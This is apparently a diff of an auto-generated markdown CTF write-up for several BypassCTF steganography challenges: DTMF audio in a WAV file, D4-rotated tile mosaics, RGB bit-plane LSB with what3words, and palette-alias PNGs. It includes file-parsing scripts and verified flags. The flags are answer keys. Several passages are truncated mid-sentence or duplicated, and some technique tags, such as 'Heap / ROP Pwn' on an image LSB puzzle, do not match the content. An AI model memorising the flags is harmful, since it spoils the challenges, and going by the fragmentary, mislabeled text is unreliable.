-- Differential Stereo & Clock Stretch (Stage 1): Taking `S = (L - R) / 2` cancels common-mode decoy tones. FFT peak analysis across the file showed every DTMF frequency was scaled by approximately `0.97561` (`1 / 1.025`), indicating a `1.025×` sample-clock stretch. Multiplying the nominal durations `[480, 600]` by `1.025` gives exact integer symbol durations `[492, 615]`. - DTMF Keymap & Packet Framing: Segment 0 (`230..10082`, 16 symbols of length `615`) encodes the pilot `0123456789ABCDEF` on a permuted 4×4 DTMF grid.
+**Core Mechanism:** - **Differential Stereo & Clock Stretch (Stage 1):** Taking `S = (L - R) / 2` cancels common-mode decoy tones. FFT peak analysis across the file showed every DTMF frequency was scaled by approximately `0.97561` (`1 / 1.025`), indicating a `1.025×` sample-clock stretch. Multiplying the nominal durations `[480, 600]` by `1.025` gives exact integer symbol durations `[492, 615]`. - **DTMF Keymap & Packet Framing:** Segment 0 (`230..10082`, 16 symbols of length `615`) encodes the pilot `0123456789ABCDEF` on a permuted 4×4 DTMF grid.
 
-## Step-by-Step Execution
-1. 1. Nocturne Relay: Points: 250 Solves: 81 Solves Author: `jasuskixd`
-2. Challenge Overview: `Nocturne_Relay.wav` is a stereo 8000 Hz PCM WAV container embedding two custom metadata chunks (`nrly`, `nIDX`) and a 6.86 MB payload chunk (`nARC`). Solving the challenge requires two stages: 1.
-3. Initial Observations: 1. Audio format inspection via `file` and `wave`: 2. Channel comparison showed Left and Right are not identical (`L==R? False`, `max|L-R|: 9274`). 3.
-4. Technical Analysis: - Differential Stereo & Clock Stretch (Stage 1): Taking `S = (L - R) / 2` cancels common-mode decoy tones. FFT peak analysis across the file showed every DTMF frequency was scaled by approximately `0.97561` (`1 /...
-5. Solution Walkthrough: Step 1: Extract the RIFF Chunk Specifications Scanned the WAV header and dumped `nrly` and `nIDX` to discover the `NR2` DTMF protocol and the `nARC` (`NRC4`) 61-chunk archive format.
-6. Solution Script / Proof of Concept: Reusable `NRC4` decryption helper (`scratch/nrc4.py`):
+## Chronological Investigation & Execution
+### Step 1: 1. Nocturne Relay
+**Points:** 250 **Solves:** 81 Solves **Author:** `jasuskixd`
 
-## Scripts & Terminal Output Proof
-### `inspect_wav.py`
+*Script (`inspect_wav.py`):*
 ```python
 import struct
 import wave
@@ -13079,14 +13335,24 @@ while pos + 8 <= len(b):
 print("\nTrailing bytes:", len(b)-pos)
 ```
 
-### Terminal Output 1
+- Screenshot: Wav Riff Inspection (`./evidence/nocturne-relay/01-wav-riff-inspection.png`)
+
+### Step 2: Challenge Overview
+`Nocturne_Relay.wav` is a stereo 8000 Hz PCM WAV container embedding two custom metadata chunks (`nrly`, `nIDX`) and a 6.86 MB payload chunk (`nARC`). Solving the challenge requires two stages: 1.
+
+*Output (Terminal Output 1):*
 ```text
 RIFF (little-endian) data, WAVE audio, Microsoft PCM, 16 bit, stereo 8000 Hz
 channels: 2 sampwidth: 2 framerate: 8000 nframes: 421695 duration: 52.711875
 min/max/mean/std: -13267 13173 20.383964713833457 4712.885645870452
 ```
 
-### Terminal Output 2
+- Screenshot: Dtmf Dispatch Recovery (`./evidence/nocturne-relay/02-dtmf-dispatch-recovery.png`)
+
+### Step 3: Initial Observations
+1. Audio format inspection via `file` and `wave`: 2. Channel comparison showed Left and Right are not identical (`L==R? False`, `max|L-R|: 9274`). 3. Parsing the RIFF container revealed three non-standard chunks alongside `fmt ` and `data`: 4.
+
+*Output (Terminal Output 2):*
 ```text
 File size: 8549346
 Header: b'RIFF\xdas\x82\x00WAVE' RIFF size: 8549338
@@ -13098,12 +13364,30 @@ Chunk b'nARC' at 1687594, size 6861744
 Total chunks: 5, end pos: 8549346, file size: 8549346
 ```
 
-## Evidence & Screenshots
-- Wav Riff Inspection (`./evidence/nocturne-relay/01-wav-riff-inspection.png`)
-- Dtmf Dispatch Recovery (`./evidence/nocturne-relay/02-dtmf-dispatch-recovery.png`)
-- Archive Payload Verification (`./evidence/nocturne-relay/03-archive-payload-verification.png`)
-- Recovered Archive Checkpoints (`./evidence/nocturne-relay/04-recovered-archive-checkpoints.png`)
-- Terminal Chunk61 Final Flag (`./evidence/nocturne-relay/05-terminal-chunk61-final-flag.png`)
+- Screenshot: Archive Payload Verification (`./evidence/nocturne-relay/03-archive-payload-verification.png`)
+
+### Step 4: Technical Analysis
+- **Differential Stereo & Clock Stretch (Stage 1):** Taking `S = (L - R) / 2` cancels common-mode decoy tones. FFT peak analysis across the file showed every DTMF frequency was scaled by approximately `0.97561` (`1 / 1.025`), indicating a `1.025×`...
+
+*Output (Terminal Output 3):*
+```text
+Pilot unique keys: 16
+Keymap grid (row x col):
+  row 0 : ['0', '8', '7', '1']
+  row 1 : ['A', '2', 'F', '4']
+  row 2 : ['3', 'C', 'E', '5']
+  row 3 : ['9', '6', 'B', 'D']
+```
+
+- Screenshot: Recovered Archive Checkpoints (`./evidence/nocturne-relay/04-recovered-archive-checkpoints.png`)
+
+### Step 5: Solution Walkthrough
+Step 1: Extract the RIFF Chunk Specifications Scanned the WAV header and dumped `nrly` and `nIDX` to discover the `NR2` DTMF protocol and the `nARC` (`NRC4`) 61-chunk archive format.
+
+- Screenshot: Terminal Chunk61 Final Flag (`./evidence/nocturne-relay/05-terminal-chunk61-final-flag.png`)
+
+### Step 6: Solution Script / Proof of Concept
+Reusable `NRC4` decryption helper (`scratch/nrc4.py`):
 
 ## Verified Flag
 ```text
@@ -13111,7 +13395,7 @@ BYPASS_CTF{nocturne_relay_155faf4e66694bf62f8d6094d2c275e6}
 ```
 
 ## Takeaway
-Deterministic verification across all Steganography layers recovered Nocturne Relay.
+Deterministic verification across all Steganography stages recovered Nocturne Relay.
 
 ---
 
@@ -13124,277 +13408,85 @@ Deterministic verification across all Steganography layers recovered Nocturne Re
 - **Techniques:** Reed-Solomon / ECC, LSB / Stego, SAT / Z3 Solver
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Tile Normalization, Hamming(15,11), Domino DP & 50-Bit SA. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/the-brick-tax)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Tile Normalization, Hamming(15,11), Domino DP & 50-Bit SA. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-The Brick Tax hides a multi-layer cryptographic receipt inside a 10×10 mosaic of 24×24-pixel stone tiles. Each tile is rotated/reflected under the dihedral group D4, encoded in a 4-level grayscale palette, and bordered by Hamming(15,11) error-corrected edge dots. An approach-first strategy decomposes the solve into five clean stages: 1. Visual & Layer Triage: Isolate the XOR-recovered tile grid (SOLVED_xor.png) and 6× nearest-neighbor upscaled instruction band (top_text.png). 2.
+**Core Mechanism:** The Brick Tax hides a multi-layer cryptographic receipt inside a 10×10 mosaic of 24×24-pixel stone tiles. Each tile is rotated/reflected under the dihedral group D4, encoded in a 4-level grayscale palette, and bordered by Hamming(15,11) error-corrected edge dots. An approach-first strategy decomposes the solve into five clean stages: 1. Visual & Layer Triage: Isolate the XOR-recovered tile grid (SOLVED_xor.png) and 6× nearest-neighbor upscaled instruction band (top_text.png). 2.
 
-## Step-by-Step Execution
-1. The Brick Tax: Approach-First Steganography & Combinatorial Optimization: D4 Tile Normalization, Hamming(15,11) Edge Jigsaw, Broken-Profile Domino DP & 50-Bit Simulated Annealing
-2. Step-by-Step Technical Walkthrough: 3.1 Workspace Triage, Stone Normalization & Hamming(15,11) Edges In D:\CTF\BypassCTF\brick_tax\, SOLVED_xor.png isolates the 240×240 tile region at pixel offset (56, 72) in 4 grayscale levels (0, 85, 170, 255 -> 0..3),...
+## Chronological Investigation & Execution
+### Step 1: The Brick Tax
+Approach-First Steganography & Combinatorial Optimization: D4 Tile Normalization, Hamming(15,11) Edge Jigsaw, Broken-Profile Domino DP & 50-Bit Simulated Annealing
 
-## Scripts & Terminal Output Proof
-### `solve_sl2.py`
+*Script (`inspect1.py`):*
 ```python
-import numpy as np
+import struct, zlib, hashlib
+from collections import Counter
 from PIL import Image
+import numpy as np
 
 p = r"D:\CTF\BypassCTF\brick_tax\The_Brick_Tax (1).png"
-arr = np.array(Image.open(p), dtype=np.int16)
-R, G, B = arr[:, :, 0], arr[:, :, 1], arr[:, :, 2]
-A = ((G - R) // 2)[::6, ::6]
-C = ((G - B) // 2)[::6, ::6]
-N = 353
+data = open(p, "rb").read()
+print("File size:", len(data))
+print("SHA256:", hashlib.sha256(data).hexdigest())
+print("Magic:", data[:8])
 
-A_c = np.where((A >= 0) & (A <= 3), A, 0).astype(np.int32)
-C_c = np.where((C >= 0) & (C <= 3), C, 0).astype(np.int32)
+pos = 8
+chunks = []
+while pos < len(data):
+    length = struct.unpack(">I", data[pos:pos+4])[0]
+    ctype = data[pos+4:pos+8]
+    cdata = data[pos+8:pos+8+length]
+    crc = struct.unpack(">I", data[pos+8+length:pos+12+length])[0]
+    calc_crc = zlib.crc32(ctype + cdata) & 0xFFFFFFFF
+    ok = (crc == calc_crc)
+    chunks.append((ctype, length, ok, pos))
+    if ctype != b"IDAT":
+        print(f"  [{pos}] {ctype!r} len={length} crc_ok={ok} data={cdata[:300]!r}")
+    pos += 12 + length
+    if ctype == b"IEND":
+        break
 
-a1, a2 = (68, 5), (68, 347)
-c1, c2 = (301, 73), (199, 279)
+print(f"Total chunks up to IEND: {len(chunks)}, IEND end pos: {pos}, trailing bytes: {len(data)-pos}")
+if len(data) - pos > 0:
+    tail = data[pos:]
+    print("Trailing len:", len(tail))
+    print("Trailing first 300:", tail[:300])
+    print("Trailing last 200:", tail[-200:])
 
-def inv(x):
-    return pow(int(x) % N, N - 2, N)
+cc = Counter(c[0] for c in chunks)
+print("Chunk counts:", dict(cc))
+bad = [c for c in chunks if not c[2]]
+print("Bad CRCs:", bad)
 
-# Check what M[:, 1] is in both (r, c) and (c, r) conventions!
-for label, p1, p2, q1, q2 in [("dir", a1, a2, c1, c2), ("swap", a1, a2, c2, c1)]:
-    dc = (p2[1] - p1[1]) % N
-    vr = (q2[0] - q1[0]) % N
-    vc = (q2[1] - q1[1]) % N
-    di = inv(dc)
-    m01 = (vr * di) % N
-    m11 = (vc * di) % N
-    print(f"{label}: col2 of M = ({m01}, {m11}) [signed: ({m01 if m01<N//2 else m01-N}, {m11 if m11<N//2 else m11-N})]")
+im = Image.open(p)
+print("PIL:", im.format, im.mode, im.size)
+print("info keys:", list(im.info.keys()))
+for k, v in im.info.items():
+    print(f"  {k}: {repr(v)[:300]}")
 
-# Also check the inverse direction: C -> A!
-# Wait: for A marks, dr=0, so M_CA @ (c2 - c1) = (0, -11) -> gives a linear constraint on row 0 of M_CA!
-# Search ALL det=1 (and det=-1) matrices M_AC mapping a1->q1, a2->q2!
-# Fast check: only check 1000 points first (e.g. a grid or first 5 rows) for non-uniform XOR or SUB or correlation!
-# If the hidden image is smooth or structured, neighbor correlation of (A ^ C_mapped) on a 50x50 patch or 10 rows is HUGE!
+arr = np.array(im)
+print("Array shape:", arr.shape, arr.dtype)
+for i in range(arr.shape[2]):
+    ch = arr[:, :, i]
+    print(f"Channel {i}: min={ch.min()} max={ch.max()} mean={ch.mean():.4f} std={ch.std():.4f} bit0_mean={(ch&1).mean():.5f}")
 
-rr_s = np.arange(N, dtype=np.int32)
-# Use a horizontal strip of 10 adjacent rows to test h-corr of A^Cv and (A-Cv)%4!
-best = []
-for label, p1, p2, q1, q2 in [("dir", a1, a2, c1, c2), ("swap", a1, a2, c2, c1)]:
-    dc = (p2[1] - p1[1]) % N
-    vr = (q2[0] - q1[0]) % N
-    vc = (q2[1] - q1[1]) % N
-    di = inv(dc)
-    m01 = (vr * di) % N
-    m11 = (vc * di) % N
-    # Sample 40 adjacent rows (r, c) and (r, c+1)
-    # Wait: better to sample 20 rows across the image, pairs (r, c) and (r, c+1)
-    rows = np.linspace(0, N - 1, 20, dtype=np.int32)
-    rr = np.repeat(rows, N)
-    cc = np.tile(np.arange(N, dtype=np.int32), 20)
-    a_val = A_c[rr, cc]
-    # Precompute base term: m01*c + ...
-    # Actually we only need to loop m00 in 0..N-1 for det=+1 and det=-1
-    # Since m11*m00 - m01*m10 = det, solve for m10 = (m11*m00 - det) * inv(m01)
-    inv_m01 = inv(m01)
-    # Precompute dr_v = (rr - p1[0]) % N, dc_v = (cc - p1[1]) % N
-    drv = (rr - p1[0]) % N
-    dcv = (cc - p1[1]) % N
-    base_r = (q1[0] + m01 * dcv) % N
-    base_c = (q1[1] + m11 * dcv) % N
-    for det in [1, N - 1]:
-        for m00 in range(N):
-            m10 = ((m11 * m00 - det) * inv_m01) % N
-            rp = (base_r + m00 * drv) % N
-            cp = (base_c + m10 * drv) % N
-            cv = C_c[rp, cp]
-            xv = a_val ^ cv
-            dv = (a_val - cv) & 3
-            # Check count of 0s (if structured image has lots of background/foreground) OR horizontal correlation!
-            eq = np.sum(xv == 0)
-            # Quick horizontal correlation: compare adjacent elements inside each row
-            xv2 = xv.reshape(20, N)
-            dv2 = dv.reshape(20, N)
-            hx = np.sum(xv2[:, :-1] == xv2[:, 1:])
-            hd = np.sum(dv2[:, :-1] == dv2[:, 1:])
-            score = max(abs(eq - len(xv) / 4) / (len(xv)**0.5), (hx - 20 * 352 / 4) / ((20*352)**0.5), (hd - 20 * 352 / 4) / ((20*352)**0.5))
-            if score > 4.5:
-                print(f"HIT! {label} det={det if det==1 else -1} M=[[{m00},{m01}],[{m10},{m11}]] eq={eq}/{len(xv)} hx={hx} hd={hd} score={score:.2f}")
-                best.append((score, label, det, m00, m01, m10, m11))
-
-print(f"Done. Total hits: {len(best)}")
-best.sort(reverse=True)
-for b in best[:10]:
-    print(" ", b)
+if arr.shape[2] >= 3:
+    r = arr[:, :, 0].astype(np.int16)
+    g = arr[:, :, 1].astype(np.int16)
+    b = arr[:, :, 2].astype(np.int16)
+    for name, d in [("R-G", r-g), ("R-B", r-b), ("G-B", g-b)]:
+        print(f"{name}: min={d.min()} max={d.max()} mean={d.mean():.4f} std={d.std():.4f} nonzero={(d!=0).sum()}")
+        if (d != 0).sum() > 0:
+            vals, cnts = np.unique(d.ravel(), return_counts=True)
+            order = np.argsort(-cnts)[:15]
+            print("  top vals:", [(int(vals[k]), int(cnts[k])) for k in order])
 ```
 
-### `solve_tax.py`
-```python
-import heapq, hashlib, zlib
-import solve_wall_fast as sw
-
-# Get both solutions (R=2 and R=3)
-sols = []
-for ri in (2, 3):
-    s, _ = sw.solve_fast(sw.top_s[2], sw.bot_s[0], sw.left_s[0], sw.right_s[ri], max_nodes=10000)
-    if s:
-        sols.append((ri, s))
-
-def dijkstra(costs_grid):
-    # Start (0,0) -> End (9,9) using (N, W, S, E) costs
-    pq = [(0, 0, 0, [(0, 0)])]
-    dist = {(0, 0): 0}
-    dirs = [(-1, 0, 0), (0, -1, 1), (1, 0, 2), (0, 1, 3)]  # dr, dc, cost_idx
-    while pq:
-        d, r, c, path = heapq.heappop(pq)
-        if (r, c) == (9, 9):
-            return d, path
-        if d > dist.get((r, c), float("inf")):
-            continue
-        for dr, dc, idx in dirs:
-            nr, nc = r + dr, c + dc
-            if 0 <= nr < 10 and 0 <= nc < 10:
-                nd = d + costs_grid[r][c][idx]
-                if nd < dist.get((nr, nc), float("inf")):
-                    dist[(nr, nc)] = nd
-                    heapq.heappush(pq, (nd, nr, nc, path + [(nr, nc)]))
-    return None, None
-
-for ri, sol in sols:
-    raw_rec = b"".join(sw.stones[sol[r][c]]["bs"][10:64] for r in range(10) for c in range(10))
-    inv_rec = bytes(b ^ 0xFF for b in raw_rec)
-    pay = inv_rec[2:562]
-    print(f"\n=== SOL R={ri} | inv_len={int.from_bytes(inv_rec[:2], 'big')} ===")
-
-    # Build cost grids for both raw and inv
-    for mode in ("inv", "raw"):
-        cg = []
-        for r in range(10):
-            row = []
-            for c in range(10):
-                bs = sw.stones[sol[r][c]]["bs"]
-                if mode == "inv":
-                    bs = bytes(b ^ 0xFF for b in bs)
-                row.append([int.from_bytes(bs[2+2*j:4+2*j], "big") for j in range(4)])
-            cg.append(row)
-
-        cost, path = dijkstra(cg)
-        print(f"  [{mode}] min_cost={cost} path_len={len(path)}")
-
-        # Derive common CTF keys from min_cost
-        keys = [
-            ("cost_str_sha256", hashlib.sha256(str(cost).encode()).digest()),
-            ("cost_be4_sha256", hashlib.sha256(cost.to_bytes(4, "big")).digest()),
-            ("cost_le4_sha256", hashlib.sha256(cost.to_bytes(4, "little")).digest()),
-            ("cost_be8_sha256", hashlib.sha256(cost.to_bytes(8, "big")).digest()),
-            ("cost_mod256", bytes([cost & 0xFF])),
-            ("cost_be2", cost.to_bytes(4, "big")),
-            ("cost_le2", cost.to_bytes(4, "little")),
-        ]
-        for kn, k in keys:
-            dec = bytes(pay[i] ^ k[i % len(k)] for i in range(len(pay)))
-            if b"BYPASS" in dec or b"CTF{" in dec:
-                print(f"  *** PLAIN HIT [{mode}] {kn}: {dec[:120]}")
-            for w in (15, -15, 31):
-                try:
-                    z = zlib.decompress(dec, w)
-                    print(f"  *** ZLIB HIT [{mode}] {kn} w={w}: {z[:200]}")
-                except Exception:
-                    pass
-```
-
-### `solve_tax2.py`
-```python
-import hashlib, heapq, zlib
-import solve_wall_fast as sw
-
-sol, _ = sw.solve_fast(sw.top_s[2], sw.bot_s[0], sw.left_s[0], sw.right_s[2], max_nodes=10000)
-
-def dijkstra(cg, start=(0, 0), end=(9, 9), order=(0, 1, 2, 3)):
-    # order maps (N, W, S, E) to indices in the 4-cost tuple
-    pq = [(0, start[0], start[1], [start])]
-    dist = {start: 0}
-    dirs = [(-1, 0, order[0]), (0, -1, order[1]), (1, 0, order[2]), (0, 1, order[3])]
-    while pq:
-        d, r, c, path = heapq.heappop(pq)
-        if (r, c) == end:
-            return d, path
-        if d > dist.get((r, c), float("inf")):
-            continue
-        for dr, dc, idx in dirs:
-            nr, nc = r + dr, c + dc
-            if 0 <= nr < 10 and 0 <= nc < 10:
-                nd = d + cg[r][c][idx]
-                if nd < dist.get((nr, nc), float("inf")):
-                    dist[(nr, nc)] = nd
-                    heapq.heappush(pq, (nd, nr, nc, path + [(nr, nc)]))
-    return None, None
-
-def sha256_ctr(seed: bytes, n: int) -> bytes:
-    out = bytearray()
-    ctr = 0
-    while len(out) < n:
-        out.extend(hashlib.sha256(seed + ctr.to_bytes(4, "big")).digest())
-        ctr += 1
-    return bytes(out[:n])
-
-def try_key(label, pay, key):
-    dec = bytes(pay[i] ^ key[i % len(key)] for i in range(len(pay)))
-    if b"BYPASS" in dec or b"CTF{" in dec:
-        print(f"*** PLAIN HIT [{label}]: {dec[:160]}")
-        return True
-    for w in (15, -15, 31):
-        try:
-            z = zlib.decompress(dec, w)
-            print(f"*** ZLIB HIT [{label}] w={w}: {z[:200]}")
-            return True
-        except Exception:
-            pass
-    return False
-
-raw_rec = b"".join(sw.stones[sol[r][c]]["bs"][10:64] for r in range(10) for c in range(10))
-inv_rec = bytes(b ^ 0xFF for b in raw_rec)
-pay = inv_rec[2:562]
-
-for mode in ("inv", "raw"):
-    cg, sg = [], []
-    for r in range(10):
-        cr, sr = [], []
-        for c in range(10):
-            bs = sw.stones[sol[r][c]]["bs"]
-            if mode == "inv":
-                bs = bytes(b ^ 0xFF for b in bs)
-            sr.append(int.from_bytes(bs[0:2], "big"))
-            cr.append([int.from_bytes(bs[2+2*j:4+2*j], "big") for j in range(4)])
-        cg.append(cr)
-        sg.append(sr)
-
-    cost, path = dijkstra(cg)
-    p_sers = [sg[r][c] for r, c in path]
-    p_bytes = b"".join(x.to_bytes(2, "big") for x in p_sers)
-    print(f"[{mode}] cost={cost} path_sers={p_sers[:6]}... (len={len(p_sers)})")
-
-    seeds = [
-        ("cost_str", str(cost).encode()),
-        ("cost_be4", cost.to_bytes(4, "big")),
-        ("cost_le4", cost.to_bytes(4, "little")),
-        ("p_sers_be", p_bytes),
-        ("p_sers_csv", ",".join(map(str, p_sers)).encode()),
-        ("p_sers_sum", str(sum(p_sers)).encode()),
-    ]
-    for nm, sd in seeds:
-        try_key(f"{mode}_{nm}_sha", pay, hashlib.sha256(sd).digest())
-        try_key(f"{mode}_{nm}_ctr", pay, sha256_ctr(sd, len(pay)))
-    # Simple single-byte / 2-byte XOR from path serials
-    xor_ser = 0
-    for x in p_sers:
-        xor_ser ^= x
-    try_key(f"{mode}_xor_ser_be2", pay, xor_ser.to_bytes(2, "big"))
-    try_key(f"{mode}_xor_ser_b1", pay, bytes([xor_ser & 0xFF]))
-
-print("done")
-```
-
-### decrypt_flag.log
+*Output (decrypt_flag.log):*
 ```text
 ��N e w   b e s t   v a l i d   e n e r g y :   1 2 5   ( r e s t a r t = 1 8 ) 
  
@@ -13411,7 +13503,62 @@ print("done")
  
 ```
 
-### find_flag.log
+### Step 2: Step-by-Step Technical Walkthrough
+3.1 Workspace Triage, Stone Normalization & Hamming(15,11) Edges In D:\CTF\BypassCTF\brick_tax\, SOLVED_xor.png isolates the 240×240 tile region at pixel offset (56, 72) in 4 grayscale levels (0, 85, 170, 255 -> 0..3), while top_text.png (upscaled 6× nearest-neighbor) preserves...
+
+*Script (`inspect2.py`):*
+```python
+import numpy as np
+from PIL import Image
+
+p = r"D:\CTF\BypassCTF\brick_tax\The_Brick_Tax (1).png"
+arr = np.array(Image.open(p), dtype=np.int16)
+H, W, _ = arr.shape
+N = H // 6
+print(f"Image: {W}x{H}, Grid: {N}x{N} cells of 6x6")
+
+R, G, B = arr[:, :, 0], arr[:, :, 1], arr[:, :, 2]
+RG = R - G
+RB = R - B
+GB = G - B
+
+# Check if R-G, R-B, G-B are constant within each 6x6 block
+for name, d in [("R-G", RG), ("R-B", RB), ("G-B", GB)]:
+    blocks = d.reshape(N, 6, N, 6).transpose(0, 2, 1, 3)
+    const = (blocks == blocks[:, :, 0:1, 0:1]).all(axis=(2, 3))
+    print(f"{name}: constant in {const.sum()}/{N*N} 6x6 cells")
+
+# Check if R, G, B themselves are constant within 6x6 blocks
+for name, ch in [("R", R), ("G", G), ("B", B)]:
+    blocks = ch.reshape(N, 6, N, 6).transpose(0, 2, 1, 3)
+    const = (blocks == blocks[:, :, 0:1, 0:1]).all(axis=(2, 3))
+    print(f"{name}: constant in {const.sum()}/{N*N} 6x6 cells")
+
+# Extract 353x353 cell values
+rg_c = RG[::6, ::6]
+rb_c = RB[::6, ::6]
+gb_c = GB[::6, ::6]
+
+# Find the registration marks (outliers where R-G > 0 or G-B < 0)
+ys, xs = np.where((rg_c > 0) | (gb_c < 0))
+print(f"\nOutlier cells ({len(ys)}):")
+for y, x in zip(ys, xs):
+    print(f"  cell (row={y}, col={x}) px=({x*6},{y*6}): R-G={rg_c[y,x]}, R-B={rb_c[y,x]}, G-B={gb_c[y,x]}, RGB=({R[y*6,x*6]},{G[y*6,x*6]},{B[y*6,x*6]})")
+
+# Print distributions of (G-R)//2 and (G-B)//2
+print("\nUnique pairs of (R-G, G-B) and counts:")
+pairs = np.stack([rg_c.ravel(), gb_c.ravel()], axis=1)
+u, c = np.unique(pairs, axis=0, return_counts=True)
+for (a, b), cnt in zip(u, c):
+    print(f"  (R-G={a:+d}, G-B={b:+d}): {cnt}")
+
+# Check symmetry/correlation of G-R and G-B
+print("\nMin/max of R, G, B relative to (R+G+B)/3 or G:")
+print("G - R unique:", np.unique(G - R))
+print("G - B unique:", np.unique(G - B))
+```
+
+*Output (find_flag.log):*
 ```text
 ��T a r g e t   M I N _ C O S T   =   3 4 0 0 3 7 
  
@@ -13459,22 +13606,26 @@ Systematic Steganography analysis and verification resolved The Brick Tax.
 - **Techniques:** LSB / Stego, Heap / ROP Pwn, Geolocation / OSINT, SAT / Z3 Solver
 
 ## Challenge Description
-> 
+> Inspecting D:\Downloads\The_Colours_We_Lost.png in read-only mode confirms an intact 1,296,425-byte 1920×1080 8-bit RGB PNG with zero trailing bytes after IEND and zero tEXt/zTXt/iTXt metadata chunks—pointing directly to spatial bit-plane steganography. 3.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Inspecting D:\Downloads\The_Colours_We_Lost.png in read-only mode confirms an intact 1,296,425-byte 1920×1080 8-bit RGB PNG with zero trailing bytes after IEND and zero tEXt/zTXt/iTXt metadata chunks—pointing directly to spatial bit-plane steganography. 3. Channel & Bit-Plane Extraction (RGB Order) Extracting bit plane 0 (val & 1) independently for each color channel across the target region (y = 410..660, x = 110..920) cleanly isolates one uppercase word per channel in standard R -> G -> B order: 4.
 
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Lossless PNG Triage, RGB Bit-Plane 0 Extraction & what3words Geocoding. Figure 5.2 — User-Provided Verification Screenshot showing the 
 
-## Core Mechanism / Vulnerability / Math
-Inspecting D:\Downloads\The_Colours_We_Lost.png in read-only mode confirms an intact 1,296,425-byte 1920×1080 8-bit RGB PNG with zero trailing bytes after IEND and zero tEXt/zTXt/iTXt metadata chunks—pointing directly to spatial bit-plane steganography. 3.
+**Core Mechanism:** Inspecting D:\Downloads\The_Colours_We_Lost.png in read-only mode confirms an intact 1,296,425-byte 1920×1080 8-bit RGB PNG with zero trailing bytes after IEND and zero tEXt/zTXt/iTXt metadata chunks—pointing directly to spatial bit-plane steganography. 3.
 
-## Step-by-Step Execution
-1. The Colours We Lost: Approach-First Steganography & OSINT Analysis: Lossless Artifact Triage, RGB Bit-Plane 0 Extraction, what3words Geocoding & Coordinate Rounding
-2. Executive Summary: The Colours We Lost combines classic RGB least-significant-bit (LSB) spatial steganography with what3words OSINT geocoding.
-3. Lessons Learned: Lossless Artifact Discipline: Lossless disk inspection is mandatory for spatial LSB steganography; never analyze chat-compressed or platform-reencoded JPEG derivatives.
+## Chronological Investigation & Execution
+### Step 1: The Colours We Lost
+Approach-First Steganography & OSINT Analysis: Lossless Artifact Triage, RGB Bit-Plane 0 Extraction, what3words Geocoding & Coordinate Rounding
+
+### Step 2: Executive Summary
+The Colours We Lost combines classic RGB least-significant-bit (LSB) spatial steganography with what3words OSINT geocoding. A critical first-principles triage step catches a common operational pitfall: chat-attached JPEG copies undergo lossy re-encoding (4:2:0 chroma...
+
+### Step 3: Lessons Learned
+Lossless Artifact Discipline: Lossless disk inspection is mandatory for spatial LSB steganography; never analyze chat-compressed or platform-reencoded JPEG derivatives.
 
 ## Verified Flag
 ```text
@@ -13495,20 +13646,24 @@ Systematic Steganography analysis and verification resolved The Colours We Lost.
 - **Techniques:** Reed-Solomon / ECC, LSB / Stego, SAT / Z3 Solver
 
 ## Challenge Description
-> 
+> Direct inspection of D:\CTF\BypassCTF\drawer\The_Drawer_Ledger (1).png confirms an unmodified PNG container with standard chunk ordering and zero post-IEND data. Palette analysis reveals the exact 64×4 alias structure:
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/the-drawer-ledger)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Direct inspection of D:\CTF\BypassCTF\drawer\The_Drawer_Ledger (1).png confirms an unmodified PNG container with standard chunk ordering and zero post-IEND data. Palette analysis reveals the exact 64×4 alias structure:
 
-## Core Mechanism / Vulnerability / Math
-Direct inspection of D:\CTF\BypassCTF\drawer\The_Drawer_Ledger (1).png confirms an unmodified PNG container with standard chunk ordering and zero post-IEND data. Palette analysis reveals the exact 64×4 alias structure:
+**Core Mechanism:** Direct inspection of D:\CTF\BypassCTF\drawer\The_Drawer_Ledger (1).png confirms an unmodified PNG container with standard chunk ordering and zero post-IEND data. Palette analysis reveals the exact 64×4 alias structure:
 
-## Step-by-Step Execution
-1. The Drawer Ledger: Palette-Alias Steganography, Permutation Recovery, DRWR SAT Solving & RM(4,10) Reed-Muller Majority-Logic Decoding
-2. Executive Summary & Threat/Puzzle Model: The Drawer Ledger conceals a multi-layer cryptographic archive inside an apparently normal 2304×2304 paletted PNG (color_type = 3, bit_depth = 8) with zero trailing bytes after IEND.
-3. Step-by-Step Technical Walkthrough: 4.1 Palette Aliasing & 8×8-Cell Grid (288×288) Readout Because each of the 64 RGB colors appears 4 times in PLTE, every pixel's palette index maps deterministically to one of 4 global ink classes (0..3) of 64 indices...
+## Chronological Investigation & Execution
+### Step 1: The Drawer Ledger
+Palette-Alias Steganography, Permutation Recovery, DRWR SAT Solving & RM(4,10) Reed-Muller Majority-Logic Decoding
+
+### Step 2: Executive Summary & Threat/Puzzle Model
+The Drawer Ledger conceals a multi-layer cryptographic archive inside an apparently normal 2304×2304 paletted PNG (color_type = 3, bit_depth = 8) with zero trailing bytes after IEND.
+
+### Step 3: Step-by-Step Technical Walkthrough
+4.1 Palette Aliasing & 8×8-Cell Grid (288×288) Readout Because each of the 64 RGB colors appears 4 times in PLTE, every pixel's palette index maps deterministically to one of 4 global ink classes (0..3) of 64 indices each without altering the rendered RGB image.
 
 ## Verified Flag
 ```text
@@ -13533,24 +13688,18 @@ Palette Deduplication: Canonicalize indexed PNG palettes by deduplicating identi
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Ladder%20Tax)
 
-## Challenge Overview & Triage
-`The Ladder Tax` is a multi-stage steganography, tomography, combinatorial optimization, and lattice-cryptanalysis challenge packaged inside a single 129-frame Animated PNG (APNG): 1. Hadamard Exposure Unmixing (Frames 1–8): Recover 8 binary planes hidden across 8 unordered `R = -B` exposure frames, revealing a plain-text specification banner and two SHA-256-verified JSON shards (`LDR0` and `LDR1`). 2. PNG Scanline Filter Log Extraction: Concatenate the PNG scanline filter type bytes (base-5 digits) of Frame 0 and exposures `201..208` to recover 250 exact anchor cells `(y, x, value)`. 3.
